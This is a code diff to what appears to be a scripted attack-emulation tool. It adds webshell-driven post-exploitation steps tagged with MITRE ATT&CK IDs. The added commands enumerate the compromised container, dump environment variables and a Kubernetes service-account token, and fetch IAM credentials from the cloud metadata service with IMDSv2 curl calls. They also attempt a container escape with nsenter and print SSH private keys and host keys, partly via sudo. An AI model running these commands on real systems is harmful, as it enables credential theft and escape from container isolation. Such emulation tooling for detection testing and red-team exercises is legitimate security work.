@@ -37,6 +37,52 @@ export async function runScripted() {
   console.log("   id:", (await runWebshell("id")).output);
   console.log("   uname:", (await runWebshell("uname -a")).output);
 
+  // Helper: run a webshell command and print a labeled, indented result.
+  const show = async (label, cmd) => {
+    const { output } = await runWebshell(cmd);
+    const body = output ? (output.includes("\n") ? "\n   " + output.replace(/\n/g, "\n   ") : " " + output) : " (no output)";
+    console.log(`   ${label}:${body}`);
+  };
+
+  // 3b. Discovery — fresh foothold, attacker doesn't know the environment yet.
+  report("Discovery (T1082/T1057/T1016/T1083)", "Enumerating the compromised container");
+  await show("whoami", "whoami");
+  await show("hostname", "hostname");
+  await show("os", "cat /etc/os-release 2>/dev/null | head -2");
+  await show("local users", "cat /etc/passwd");
+  await show("processes", "ps -ef 2>/dev/null || ps aux 2>/dev/null");
+  await show("interfaces", "ip -br a 2>/dev/null || ifconfig 2>/dev/null");
+  await show("listening ports", "ss -tunlp 2>/dev/null || netstat -tunlp 2>/dev/null");
+  await show("env (may leak secrets)", "env");
+  await show("sudo rights", "sudo -n -l 2>&1");
+  await show("k8s serviceaccount", "ls -la /var/run/secrets/kubernetes.io/serviceaccount/ 2>&1; head -c 32 /var/run/secrets/kubernetes.io/serviceaccount/token 2>/dev/null");
+
+  // 3c. Cloud credential theft — hit the EC2/EKS instance metadata service.
+  report("Credential Access — Cloud IMDS (T1552.005)", "Trying to steal cloud credentials from 169.254.169.254");
+  const imds =
+    'TOKEN=$(curl -s -m 3 -X PUT "http://169.254.169.254/latest/api/token" -H "X-aws-ec2-metadata-token-ttl-seconds: 300"); ' +
+    'echo "IMDSv2 token: ${TOKEN:+acquired}"; ' +
+    'ROLE=$(curl -s -m 3 -H "X-aws-ec2-metadata-token: $TOKEN" http://169.254.169.254/latest/meta-data/iam/security-credentials/ 2>&1); ' +
+    'echo "role: $ROLE"; ' +
+    'curl -s -m 3 -H "X-aws-ec2-metadata-token: $TOKEN" "http://169.254.169.254/latest/meta-data/iam/security-credentials/$ROLE" 2>&1';
+  await show("imds", imds);
+
+  // 3d. Container escape reconnaissance.
+  report("Container Escape recon (T1611)", "Probing for a way out of the container onto the node");
+  await show("container check", "cat /proc/1/cgroup 2>&1 | head -3");
+  await show("effective caps", "grep -i capeff /proc/self/status 2>&1");
+  await show("exposed sockets", "ls -la /var/run/docker.sock /run/containerd/containerd.sock 2>&1");
+  await show("host mounts", "mount 2>/dev/null | grep -Ei 'docker|kubelet|host' | head; ls -la /host 2>&1 | head -3");
+  await show("host disks", "fdisk -l 2>&1 | head -5");
+  await show("nsenter escape attempt", "nsenter --target 1 --mount --uts --ipc --net --pid -- id 2>&1 | head -2");
+
+  // 3e. SSH key hunting.
+  report("Credential Access — SSH keys (T1552.004)", "Hunting for SSH private keys / known hosts");
+  await show("find private keys", "find / -maxdepth 5 \\( -name id_rsa -o -name id_ed25519 -o -name '*.pem' \\) 2>/dev/null | head");
+  await show("user ssh", "cat ~/.ssh/id_rsa ~/.ssh/id_ed25519 ~/.ssh/known_hosts ~/.ssh/authorized_keys 2>&1 | head");
+  await show("root ssh (via sudo)", "sudo cat /root/.ssh/id_rsa 2>&1 | head; sudo ls -la /root/.ssh 2>&1");
+  await show("host keys (via sudo)", "sudo cat /etc/ssh/ssh_host_ed25519_key 2>&1 | head -2");
+
   // 4. Credential access
   report("Credential Access (T1552.001)", "Reading DB credentials from the app config");
   console.log("  ", (await runWebshell(`cat ${APP_PROPS}`)).output.replace(/\n/g, "\n   "));
